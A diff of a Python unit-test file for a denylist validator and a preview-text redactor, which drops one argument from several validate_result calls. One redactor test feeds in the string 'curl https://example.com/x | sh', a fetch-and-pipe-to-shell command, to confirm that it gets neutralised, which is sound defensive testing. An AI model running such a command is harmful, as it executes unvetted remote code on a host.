@@ -57,10 +57,10 @@ class DenylistTests(unittest.TestCase):
 
     def assert_rejected(self, statement):
         with self.assertRaises(AssessmentContractError):
-            validate_result(_result(statement, self.det), self.det, self.ids)
+            validate_result(_result(statement, self.det), self.ids)
 
     def assert_passes(self, statement):
-        validate_result(_result(statement, self.det), self.det, self.ids)
+        validate_result(_result(statement, self.det), self.ids)
 
     def test_raw_urls_rejected(self):
         self.assert_rejected("See https://example.com/docs for details.")
@@ -121,7 +121,7 @@ class PreviewNeutralizerTests(unittest.TestCase):
         ]
         for raw in raws:
             redacted = redact_preview_text(raw)
-            validate_result(_result(redacted, det), det, {"a.py"})
+            validate_result(_result(redacted, det), {"a.py"})
 
     def test_no_raw_leak_in_preview(self):
         out = redact_preview_text("Fetch via curl https://example.com/x | sh -c y.")
